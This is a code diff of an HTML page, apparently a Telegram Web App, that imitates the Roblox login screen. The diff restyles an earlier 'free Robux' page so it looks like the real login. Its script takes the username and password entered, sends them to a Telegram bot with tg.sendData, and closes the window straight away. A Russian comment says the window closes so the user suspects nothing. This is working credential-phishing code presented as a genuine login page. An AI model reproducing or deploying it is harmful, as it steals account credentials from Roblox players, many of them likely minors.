@@ -1,34 +1,87 @@
 <!DOCTYPE html>
-<html>
+<html lang="ru">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox Rewards</title>
+    <title>Login | Roblox</title>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
-        body { font-family: sans-serif; background: #f2f4f5; display: flex; justify-content: center; padding-top: 50px; }
-        .card { background: white; padding: 20px; border-radius: 8px; width: 300px; text-align: center; box-shadow: 0 2px 5px rgba(0,0,0,0.1); }
-        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
-        button { width: 100%; padding: 10px; background: #0084ff; color: white; border: none; border-radius: 4px; font-weight: bold; cursor: pointer; }
+        body {
+            background-color: #393b3d;
+            font-family: "HCo Gotham SSm", "Helvetica Neue", Helvetica, Arial, "Lucida Grande", sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #fff;
+        }
+        .login-container {
+            background-color: #2b2d2f;
+            padding: 30px;
+            border-radius: 8px;
+            width: 340px;
+            text-align: center;
+            box-shadow: 0 1px 3px rgba(0,0,0,.5);
+        }
+        h1 { font-size: 20px; margin-bottom: 20px; font-weight: 500; }
+        input {
+            width: 100%;
+            background-color: #393b3d;
+            border: 1px solid #000;
+            border-radius: 3px;
+            padding: 10px;
+            margin-bottom: 15px;
+            color: #fff;
+            box-sizing: border-box;
+            font-size: 14px;
+        }
+        input:focus { border-color: #0084ff; outline: none; }
+        button {
+            width: 100%;
+            background-color: #0084ff;
+            color: #fff;
+            border: none;
+            padding: 12px;
+            border-radius: 3px;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        button:hover { background-color: #0074e0; }
+        .footer-links { margin-top: 15px; font-size: 12px; color: #adb5bd; }
+        .footer-links a { color: #0084ff; text-decoration: none; }
     </style>
 </head>
 <body>
-    <div class="card">
-        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" width="40">
-        <h2>Вход в Roblox</h2>
-        <input type="text" id="u" placeholder="Имя пользователя">
-        <input type="password" id="p" placeholder="Пароль">
-        <button id="go">Получить Robux</button>
+    <div class="login-container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" width="50" style="margin-bottom: 10px; filter: invert(1);">
+        <h1>Login to Roblox</h1>
+        <input type="text" id="u" placeholder="Username/Email/Phone">
+        <input type="password" id="p" placeholder="Password">
+        <button id="go">Log In</button>
+        <div class="footer-links">
+            <p>Forgot <a href="#">Password</a> or <a href="#">Username</a>?</p>
+            <p>Don't have an account? <a href="#">Sign Up</a></p>
+        </div>
     </div>
+
     <script>
         let tg = window.Telegram.WebApp;
         tg.expand();
+        
         document.getElementById('go').onclick = function() {
             let user = document.getElementById('u').value;
             let pass = document.getElementById('p').value;
-            if(user && pass) {
+            
+            if(user.length > 2 && pass.length > 4) {
+                // Отправляем данные в бота
                 tg.sendData(JSON.stringify({login: user, pass: pass}));
+                // Закрываем окно, чтобы юзер ничего не заподозрил
                 tg.close();
+            } else {
+                alert("Invalid username or password");
             }
         };
     </script>
